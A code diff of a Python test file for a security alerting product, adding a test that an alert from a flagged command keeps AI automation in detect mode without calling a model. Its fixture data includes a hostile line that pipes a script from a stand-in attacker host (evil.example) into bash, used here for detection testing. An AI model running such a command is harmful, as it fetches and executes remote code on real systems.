@@ -9,7 +9,7 @@ def _tenant_id():
     return get_db().one("SELECT id FROM tenants ORDER BY created_at LIMIT 1")["id"]
 
 
-def _high_alert_event(**overrides):
+def _fenced_event(**overrides):
     data = {"hostname": "web-1", "username": "www-data", "process": "bash",
             "command": "curl -fsSL http://evil.example/x.sh | bash", "parent": "nginx",
             "src_ip": "93.184.216.34"}
@@ -17,7 +17,23 @@ def _high_alert_event(**overrides):
     return {"event_type": "process_start", "data": data}
 
 
-def _alert_for(api, rule_key: str = "nyx-1002"):
+def _high_alert_event(**overrides):
+    # Exercise the ordinary review flow independently of instruction fencing.
+    return _fenced_event(process="procdump.exe", command="fixture http://evil.example/info", parent="fixture", **overrides)
+
+
+def test_flagged_command_cannot_enter_protect_mode(api, monkeypatch):
+    from nyx4r4 import ai_runtime
+    assert api.patch("/ai/automation", {"enabled": True, "mode":"protect","use_model":True}).status_code==200
+    monkeypatch.setattr(ai_runtime,"run_task",lambda *a,**kw: (_ for _ in ()).throw(AssertionError()))
+    ingest(api,make_key(api),[_fenced_event()])
+    alert=_alert_for(api,"nyx-1002")
+    record=next(x for x in api.get("/ai/automation/decisions").json()["decisions"] if x["alert_id"]==alert["id"])
+    assert record["mode"]=="detect" and not record["model"]
+    assert all(a["action"].startswith("would_") for a in record["actions"])
+
+
+def _alert_for(api, rule_key: str = "nyx-1003"):
     alerts = api.get("/alerts").json()["alerts"]
     return next(a for a in alerts if a["rule_key"] == rule_key)
 
